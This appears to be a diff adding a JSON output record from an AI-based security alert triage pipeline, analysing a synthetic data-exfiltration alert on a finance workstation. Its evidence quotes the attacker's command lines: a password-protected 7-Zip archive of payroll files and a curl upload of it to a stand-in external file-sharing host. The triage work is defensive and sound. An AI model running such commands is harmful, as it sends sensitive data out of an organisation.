@@ -1,0 +1,324 @@
+{
+ "alert_id": "HOLD3-01",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v4",
+ "severity_ceiling": {
+  "level": "critical",
+  "reason": "impact shown: exfiltration"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD3-01",
+  "severity": "critical",
+  "summary": "User CORP\\hmoore compressed sensitive payroll documents into an encrypted archive in the local Temp folder using 7-Zip, and subsequently exfiltrated 32.5 MB of data via curl to an external file-sharing service.",
+  "claims": [
+   {
+    "text": "The alerting tool reported an archive creation followed by a large upload from workstation WS-FIN-61.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "User CORP\\hmoore used 7-Zip via command line to compress and password-protect payroll documents into an archive named q.7z in the local Temp directory.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Curl.exe was used to upload the 32.5 MB archive q.7z to the external domain transfer.filedrop-share.example at IP 203.0.113.177.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-8"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1560.001",
+    "name": "Archive via Utility",
+    "tactic": "collection",
+    "evidence_ids": [
+     "LN-7",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1567.002",
+    "name": "Exfiltration to Cloud Storage",
+    "tactic": "exfiltration",
+    "evidence_ids": [
+     "LN-8",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-FIN-61 from the network immediately to prevent further data loss.",
+   "Revoke and rotate credentials for user CORP\\hmoore.",
+   "Block outbound connections to transfer.filedrop-share.example and IP 203.0.113.177.",
+   "Collect forensic artifacts and memory dumps from WS-FIN-61 to determine if other accounts or data were compromised.",
+   "Review DLP and egress monitoring logs for additional transfers involving user CORP\\hmoore."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by NDR on host WS-FIN-61: 'Archive created, then a large upload from a workstation'. Description: 'An archive was created in Temp and outbound volume rose sharply.'",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8110 C:\\Program Files\\7-Zip\\7z.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\hmoore; command line '\"C:\\\\Program Files\\\\7-Zip\\\\7z.exe\" a -pQ4close C:\\\\Users\\\\hmoore\\\\AppData\\\\Local\\\\Temp\\\\q.7z C:\\\\Users\\\\hmoore\\\\Documents\\\\Payroll'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "32.5 MB sent to an external host: 203.0.113.177:443 (transfer.filedrop-share.example)",
+    "tags": [
+     "exfiltration"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "2 connections to 1 external destination(s): 203.0.113.177:443 (transfer.filedrop-share.example) x2 from pid [8120]",
+    "tags": []
+   },
+   {
+    "id": "LN-8",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8120 C:\\Windows\\System32\\curl.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\hmoore; command line 'curl.exe -T C:\\\\Users\\\\hmoore\\\\AppData\\\\Local\\\\Temp\\\\q.7z https://transfer.filedrop-share.example/upload'; 2 connections to 203.0.113.177:443",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1560.001 'Archive via Utility' (tactics: collection)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1567.002 'Exfiltration to Cloud Storage' (tactics: exfiltration)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD3-01",
+  "severity": "critical",
+  "summary": "User CORP\\hmoore compressed sensitive payroll documents into an encrypted archive in the local Temp folder using 7-Zip, and subsequently exfiltrated 32.5 MB of data via curl to an external file-sharing service.",
+  "claims": [
+   {
+    "text": "The alerting tool reported an archive creation followed by a large upload from workstation WS-FIN-61.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "User CORP\\hmoore used 7-Zip via command line to compress and password-protect payroll documents into an archive named q.7z in the local Temp directory.",
+    "evidence_ids": [
+     "LN-7"
+    ]
+   },
+   {
+    "text": "Curl.exe was used to upload the 32.5 MB archive q.7z to the external domain transfer.filedrop-share.example at IP 203.0.113.177.",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-8"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1560.001",
+    "name": "Archive via Utility",
+    "tactic": "collection",
+    "evidence_ids": [
+     "LN-7",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1567.002",
+    "name": "Exfiltration to Cloud Storage",
+    "tactic": "exfiltration",
+    "evidence_ids": [
+     "LN-8",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-FIN-61 from the network immediately to prevent further data loss.",
+   "Revoke and rotate credentials for user CORP\\hmoore.",
+   "Block outbound connections to transfer.filedrop-share.example and IP 203.0.113.177.",
+   "Collect forensic artifacts and memory dumps from WS-FIN-61 to determine if other accounts or data were compromised.",
+   "Review DLP and egress monitoring logs for additional transfers involving user CORP\\hmoore."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by NDR on host WS-FIN-61: 'Archive created, then a large upload from a workstation'. Description: 'An archive was created in Temp and outbound volume rose sharply.'",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8110 C:\\Program Files\\7-Zip\\7z.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\hmoore; command line '\"C:\\\\Program Files\\\\7-Zip\\\\7z.exe\" a -pQ4close C:\\\\Users\\\\hmoore\\\\AppData\\\\Local\\\\Temp\\\\q.7z C:\\\\Users\\\\hmoore\\\\Documents\\\\Payroll'; 0 connections",
+    "tags": []
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "32.5 MB sent to an external host: 203.0.113.177:443 (transfer.filedrop-share.example)",
+    "tags": [
+     "exfiltration"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "2 connections to 1 external destination(s): 203.0.113.177:443 (transfer.filedrop-share.example) x2 from pid [8120]",
+    "tags": []
+   },
+   {
+    "id": "LN-8",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 8120 C:\\Windows\\System32\\curl.exe started by C:\\Windows\\System32\\cmd.exe (pid 8100) as user CORP\\hmoore; command line 'curl.exe -T C:\\\\Users\\\\hmoore\\\\AppData\\\\Local\\\\Temp\\\\q.7z https://transfer.filedrop-share.example/upload'; 2 connections to 203.0.113.177:443",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1560.001 'Archive via Utility' (tactics: collection)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1567.002 'Exfiltration to Cloud Storage' (tactics: exfiltration)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [],
+ "final_issues": [],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "approve",
+   "critic_issues": 0,
+   "check_issues": 0
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Analyze process tree, command lines, network connections, and DNS activity on WS-FIN-61 associated with alert HOLD3-01."
+  },
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Skipped as there is no file involved."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map findings to MITRE ATT&CK techniques and check past alert history."
+  }
+ ],
+ "draft_severities": [
+  "critical"
+ ],
+ "critic_history": [
+  {
+   "round": 0,
+   "severity": "critical",
+   "verdict": "approve",
+   "issues": []
+  }
+ ],
+ "ledger_ids": [
+  "AL-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "LN-8",
+  "TI-1",
+  "TI-2",
+  "TI-3"
+ ],
+ "totals": {
+  "model_calls": 12,
+  "api_calls": 2,
+  "cached_calls": 10,
+  "tool_calls": 24,
+  "input_tokens": 33206,
+  "output_tokens": 2936,
+  "thinking_tokens": 0,
+  "total_tokens": 36142,
+  "estimated_cost_usd": 0.0173018,
+  "wall_time_s": 6.1,
+  "rate_limit_wait_s": 0,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 1,
+  "reflection_tokens": 2108,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 4,
+   "threat_intel_analyst": 3,
+   "report_writer": 1,
+   "critic": 1
+  }
+ }
+}
